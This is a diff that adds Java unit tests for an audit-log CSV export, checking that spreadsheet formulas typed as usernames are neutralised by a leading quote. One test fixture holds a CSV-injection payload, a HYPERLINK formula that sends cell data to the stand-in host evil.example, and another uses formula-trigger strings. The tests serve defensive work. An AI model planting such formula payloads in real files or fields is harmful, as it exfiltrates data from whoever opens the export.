@@ -163,6 +163,50 @@ class AuditServiceImplTest {
 			assertThat(output).contains("\"{\"\"amount\"\":1.50,\"\"currency\"\":\"\"USD\"\"}\"");
 		}
 
+		/**
+		 * The export is built out of strings an attacker chooses — the username on a LOGIN_FAILED row is
+		 * whatever was typed into the login box by someone who never had to authenticate — and it is
+		 * opened, by definition, on the workstation of the auditor investigating them. Quoting alone does
+		 * NOT stop a spreadsheet evaluating a cell; only neutralising the leading character does.
+		 */
+		@Test
+		@DisplayName("a formula in an attacker-chosen username is neutralised, not handed to the auditor's Excel")
+		void neutralisesSpreadsheetFormulas() {
+
+			var attack = auditLog(AuditAction.LOGIN_FAILED, null);
+			attack.setUsername("=HYPERLINK(\"http://evil.example/?d=\"&A2,\"Open\")");
+
+			String output = csv(attack);
+
+			// The cell is prefixed so the spreadsheet reads it as text. The payload is still legible to a
+			// human reading the record — it is evidence — it just no longer executes.
+			assertThat(output).contains("\"'=HYPERLINK(");
+			assertThat(output).doesNotContain("\"=HYPERLINK(");
+		}
+
+		@Test
+		@DisplayName("every formula trigger character is neutralised, not just the equals sign")
+		void neutralisesEveryFormulaTrigger() {
+
+			for (String payload : List.of("=cmd", "+cmd", "-cmd", "@cmd")) {
+				var attack = auditLog(AuditAction.LOGIN_FAILED, null);
+				attack.setUsername(payload);
+
+				assertThat(csv(attack))
+						.as("%s must not be left evaluable", payload)
+						.contains("\"'" + payload + "\"");
+			}
+		}
+
+		@Test
+		@DisplayName("an ordinary value is not mangled by the formula guard")
+		void leavesOrdinaryValuesAlone() {
+
+			String output = csv(auditLog(AuditAction.LOGIN_SUCCESS, null));
+
+			assertThat(output).contains("\"john.doe\"");
+		}
+
 		@Test
 		@DisplayName("a null column exports as empty, not as the word null")
 		void writesEmptyForNulls() {
